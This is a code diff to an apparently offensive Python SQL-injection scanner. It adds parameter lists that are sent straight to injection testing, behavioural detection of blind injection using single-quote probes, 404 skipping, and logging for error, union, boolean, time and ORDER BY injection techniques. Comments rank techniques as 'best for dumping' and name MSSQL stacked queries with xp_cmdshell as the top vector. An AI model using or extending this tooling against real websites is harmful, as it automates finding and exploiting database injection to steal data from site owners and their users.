@@ -790,21 +790,60 @@ class SQLiScanner:
         query = urlencode(flat)
         return f"{base}?{query}" if query else base
 
+    # ═══ v12: Params that directly map to DB columns — bypass heuristic gate ═══
+    _DIRECT_TEST_PARAMS = frozenset({
+        'id', 'uid', 'pid', 'cid', 'nid', 'tid', 'fid', 'sid', 'gid',
+        'cat', 'catid', 'cat_id', 'category', 'category_id', 'categoryid',
+        'product', 'product_id', 'productid', 'prod_id', 'prod',
+        'item', 'item_id', 'itemid',
+        'user', 'user_id', 'userid', 'username',
+        'order', 'order_id', 'orderid',
+        'article', 'article_id', 'articleid',
+        'page_id', 'pageid', 'post_id', 'postid',
+        'news_id', 'newsid', 'news',
+        'shop_id', 'store_id', 'invoice', 'invoice_id',
+        'Itemid', 'itemid', 'doc', 'docid', 'num', 'no',
+        'report', 'report_id', 'record', 'record_id',
+        'q', 'query', 'search', 'keyword', 'key', 'term',
+        'file', 'path', 'page', 'p', 'pg',
+        'action', 'act', 'cmd', 'do', 'func',
+        'name', 'title', 'slug', 'type', 'sort', 'dir',
+        'email', 'login', 'pass', 'password', 'token',
+        'table', 'column', 'field', 'db', 'database',
+        'rsd', 'section', 'module', 'mod', 'view', 'show',
+        'detail', 'info', 'data', 'content', 'text', 'msg',
+        'comment', 'reply', 'thread', 'topic', 'forum',
+        'download', 'dl', 'get', 'fetch', 'load', 'read',
+        'year', 'month', 'day', 'date', 'start', 'end',
+        'from', 'to', 'min', 'max', 'limit', 'offset',
+        'price', 'amount', 'qty', 'quantity', 'count',
+        'code', 'coupon', 'voucher', 'promo',
+    })
+
     def _prioritize_params(self, params: Dict[str, List[str]]) -> List[str]:
         """Sort parameters by injection likelihood — id/cat/pid first, utm/ref last.
-        v10f: Skip params with score <= 1 (tracking/display junk)."""
+        v12: Also filters path-segment junk and overly long param names."""
         # Params never worth injecting — pure tracking/display
         _SKIP_PARAMS = frozenset({
             'utm_source', 'utm_medium', 'utm_campaign', 'utm_term', 'utm_content',
             'fbclid', 'gclid', 'msclkid', 'ref', 'source',
             'hl', 'lang', 'language', 'locale', 'theme', 'style', 'color',
             'callback', 'jsonp', '_', 'timestamp', 'v', 'ver', 'version',
+            'tmpl', 'template', 'print', 'layout', 'format',
         })
         scored = []
         for name in params:
             name_lower = name.lower()
             if name_lower in _SKIP_PARAMS:
                 continue  # v10f: skip known-junk params entirely
+            # v12: Skip path-segment params (contain /) — these are SEO URLs parsed as params
+            if '/' in name:
+                logger.debug(f"[SQLi] Skip path-segment param: {name[:40]}")
+                continue
+            # v12: Skip absurdly long param names (>40 chars) — not real query params
+            if len(name) > 40:
+                logger.debug(f"[SQLi] Skip overly long param name: {name[:40]}...")
+                continue
             # Check exact match first
             score = self.PARAM_PRIORITY.get(name_lower, 4)
             # Pattern-based scoring
@@ -1574,14 +1613,16 @@ class SQLiScanner:
                               target_param: str = None) -> Tuple[bool, Optional[str], str]:
         """Quick heuristic test to check if parameter is injectable.
         
-        Fetches a baseline response first — if the page already contains
-        DBMS error strings, those matches are excluded to avoid false positives.
+        v12: Two-phase detection:
+          Phase 1 — DBMS error detection (original): inject quotes, look for SQL errors
+          Phase 2 — Behavioral detection (NEW): compare response length/content when
+                    injecting a single quote vs baseline. Catches blind/boolean/time targets
+                    where errors are suppressed.
         
         Args:
             url: Target URL with query parameters
             session: aiohttp session
-            target_param: If set, only test this parameter (avoids redundant work when
-                          the caller is already iterating over params).
+            target_param: If set, only test this parameter
         
         Returns:
             (is_injectable, dbms, parameter_name)
@@ -1590,17 +1631,36 @@ class SQLiScanner:
         if not params:
             return False, None, ""
         
-        # Fetch baseline response to check for pre-existing SQL error strings
-        baseline_body, _ = await self._fetch(url, session)
+        # Fetch baseline response
+        baseline_body, baseline_time = await self._fetch(url, session)
+        if not baseline_body:
+            logger.debug(f"[Heuristic] No baseline response for {url[:80]}")
+            return False, None, ""
+        
+        baseline_len = len(baseline_body)
         baseline_dbms = self._detect_dbms(baseline_body) if baseline_body else None
+        
+        # v12: Skip 404/error pages — probe URLs that don't hit real pages
+        _lower_baseline = baseline_body[:3000].lower()
+        _is_404 = any(sig in _lower_baseline for sig in (
+            '404 not found', 'page not found', 'pagina niet gevonden',
+            'seite nicht gefunden', 'page introuvable',
+            '<title>404</title>', '"status":404', "'status': 404",
+            'the page you requested', 'does not exist',
+            'could not be found', 'cannot be found',
+        ))
+        if _is_404 and baseline_len < 15000:
+            logger.debug(f"[Heuristic] Skip 404 page: {url[:80]}")
+            return False, None, ""
         
         params_to_test = [target_param] if target_param and target_param in params else list(params.keys())
         
         for param_name in params_to_test:
-            # Test each parameter
-            for payload in self.HEURISTIC_PAYLOADS[:4]:  # Quick test with first 4
+            original_value = params[param_name][0] if isinstance(params[param_name], list) else params[param_name]
+            
+            # ── Phase 1: DBMS error detection (fast — 4 payloads) ──
+            for payload in self.HEURISTIC_PAYLOADS[:4]:
                 test_params = params.copy()
-                original_value = test_params[param_name][0] if isinstance(test_params[param_name], list) else test_params[param_name]
                 test_params[param_name] = [str(original_value) + payload]
                 test_url = self._build_url(base, test_params)
                 
@@ -1610,13 +1670,59 @@ class SQLiScanner:
                 
                 dbms = self._detect_dbms(body)
                 if dbms:
-                    # If the same DBMS error already appears in baseline, it's a false positive
                     if baseline_dbms == dbms:
-                        logger.debug(f"Heuristic skip: {url} param={param_name} — "
-                                     f"DBMS error '{dbms}' already in baseline response")
+                        logger.debug(f"[Heuristic] FP: {url[:60]} param={param_name} — "
+                                     f"DBMS '{dbms}' already in baseline")
                         continue
-                    logger.info(f"Heuristic hit: {url} param={param_name} dbms={dbms}")
+                    logger.info(f"[Heuristic] DBMS error hit: {url[:80]} param={param_name} dbms={dbms}")
                     return True, dbms, param_name
+            
+            # ── Phase 2: Behavioral detection (v12 — catches blind injection) ──
+            # Single quote injection — compare response to baseline
+            test_params = params.copy()
+            test_params[param_name] = [str(original_value) + "'"]
+            quote_url = self._build_url(base, test_params)
+            quote_body, quote_time = await self._fetch(quote_url, session)
+            
+            if quote_body:
+                quote_len = len(quote_body)
+                len_diff_pct = abs(quote_len - baseline_len) / max(baseline_len, 1)
+                
+                # Significant response difference when injecting a SINGLE quote
+                # This strongly suggests the quote broke a SQL query
+                if len_diff_pct > 0.15 and baseline_len > 500:
+                    # Verify it's not just random page variation — double-check with
+                    # a second baseline fetch
+                    verify_body, _ = await self._fetch(url, session)
+                    if verify_body:
+                        verify_diff = abs(len(verify_body) - baseline_len) / max(baseline_len, 1)
+                        if verify_diff < 0.05 and len_diff_pct > (verify_diff * 3 + 0.10):
+                            logger.info(f"[Heuristic] Behavioral hit: {url[:80]} param={param_name} "
+                                       f"baseline={baseline_len} quote={quote_len} diff={len_diff_pct:.1%}")
+                            return True, None, param_name
+                
+                # Empty/near-empty response when baseline is substantial → server choked on quote
+                if quote_len < 100 and baseline_len > 1000:
+                    logger.info(f"[Heuristic] Empty response hit: {url[:80]} param={param_name} "
+                               f"baseline={baseline_len} quote={quote_len}")
+                    return True, None, param_name
+                
+                # Check for generic error indicators in injected response
+                _quote_lower = quote_body[:3000].lower()
+                _error_sigs = (
+                    'internal server error', '500 internal', 'server error',
+                    'syntax error', 'unexpected token', 'parse error',
+                    'unclosed quotation', 'unterminated string',
+                    'fatal error', 'exception', 'stack trace',
+                    'odbc', 'oledb', 'sql syntax', 'query failed',
+                )
+                if any(sig in _quote_lower for sig in _error_sigs):
+                    # Make sure the error text isn't in the baseline
+                    if not any(sig in _lower_baseline for sig in _error_sigs):
+                        logger.info(f"[Heuristic] Error signature hit: {url[:80]} param={param_name}")
+                        return True, None, param_name
+            
+            logger.debug(f"[Heuristic] No injection indicators: {url[:60]} param={param_name}")
         
         return False, None, ""
 
@@ -3139,7 +3245,10 @@ class SQLiScanner:
             # ═══ 1. URL Parameter Injection (smart-ordered) ═══
             if params:
                 ordered_params = self._prioritize_params(params)
-                logger.info(f"Testing {len(ordered_params)} params (ordered): {ordered_params}")
+                if ordered_params:
+                    logger.info(f"Testing {len(ordered_params)} params (ordered): {ordered_params}")
+                else:
+                    logger.debug(f"[SQLi] All params filtered as junk for {url[:80]}")
                 
                 # v3.6.6: Smart param scanning — prefer union/error (best for dumping)
                 # Don't break on first blind/time hit; keep looking for better injection types
@@ -3150,22 +3259,30 @@ class SQLiScanner:
                 for param_name in ordered_params:
                     logger.debug(f"Testing parameter '{param_name}' in {url}")
                     
-                    # Heuristic check — test only this specific parameter
-                    injectable, dbms, _ = await self.test_heuristic(url, session, target_param=param_name)
-                    if not injectable:
-                        continue
+                    # v12: High-value params bypass heuristic — go straight to full testing
+                    _is_direct = param_name.lower() in self._DIRECT_TEST_PARAMS or \
+                                 re.match(r'.*_?id$', param_name, re.I)
                     
-                    if not dbms:
+                    if _is_direct:
+                        # Direct test — skip heuristic, use technology detection for DBMS
                         dbms = likely_dbms[0] if likely_dbms else "mysql"
+                        logger.info(f"[SQLi] Direct-test param '{param_name}' (bypass heuristic) dbms={dbms}")
+                    else:
+                        # Standard path — heuristic check first
+                        injectable, dbms_detected, _ = await self.test_heuristic(url, session, target_param=param_name)
+                        if not injectable:
+                            continue
+                        dbms = dbms_detected if dbms_detected else (likely_dbms[0] if likely_dbms else "mysql")
+                        logger.info(f"[SQLi] Heuristic passed for '{param_name}' dbms={dbms}")
                     
                     # v11: DBMS-aware technique ordering.
-                    # MSSQL: stacked queries are the #1 vector (xp_cmdshell, linked servers).
-                    # Others: error > union > boolean > time > stacked (standard priority).
                     _is_mssql = dbms and dbms.lower() in ("mssql", "microsoft sql server")
                     
                     # Error-based test (with WAF bypass if needed)
+                    logger.debug(f"[SQLi] Trying error-based on '{param_name}' dbms={dbms}")
                     error_result = await self.test_error_based(url, param_name, dbms, session)
                     if error_result:
+                        logger.info(f"[SQLi] ✓ Error-based FOUND: {url[:80]} param={param_name}")
                         results.append(error_result)
                         break  # Error-based = best for dumping, stop immediately
                     
@@ -3178,14 +3295,18 @@ class SQLiScanner:
                             break  # MSSQL stacked = extremely powerful, stop immediately
                     
                     # Union-based test
+                    logger.debug(f"[SQLi] Trying union-based on '{param_name}'")
                     union_result = await self.test_union_based(url, param_name, dbms, session)
                     if union_result:
+                        logger.info(f"[SQLi] ✓ Union-based FOUND: {url[:80]} param={param_name}")
                         results.append(union_result)
                         break  # Union-based = best for dumping, stop immediately
                     
                     # Boolean-based test
+                    logger.debug(f"[SQLi] Trying boolean-based on '{param_name}'")
                     boolean_result = await self.test_boolean_based(url, param_name, session)
                     if boolean_result:
+                        logger.info(f"[SQLi] ✓ Boolean-based FOUND: {url[:80]} param={param_name}")
                         results.append(boolean_result)
                         if not best_result or best_result.injection_type not in _GOOD_TYPES:
                             best_result = boolean_result
@@ -3193,8 +3314,10 @@ class SQLiScanner:
                         continue
                     
                     # Time-based test (last resort) — v7.0: pass dbms_hint for short-circuit
+                    logger.debug(f"[SQLi] Trying time-based on '{param_name}'")
                     time_result = await self.test_time_based(url, param_name, session, dbms_hint=dbms)
                     if time_result:
+                        logger.info(f"[SQLi] ✓ Time-based FOUND: {url[:80]} param={param_name}")
                         results.append(time_result)
                         if not best_result:
                             best_result = time_result
@@ -3214,7 +3337,12 @@ class SQLiScanner:
                     # ORDER BY clause injection (for sort/order params)
                     orderby_result = await self.test_order_by_injection(url, param_name, session)
                     if orderby_result:
+                        logger.info(f"[SQLi] ✓ ORDER BY FOUND: {url[:80]} param={param_name}")
                         results.append(orderby_result)
+                    
+                    # v12: Log that all techniques failed for this param
+                    if not error_result and not union_result and not boolean_result and not time_result:
+                        logger.info(f"[SQLi] ✗ All techniques failed for '{param_name}' on {url[:80]}")
                 
                 # v3.6.6: Sort results — put best dumpable types first
                 if len(results) > 1:
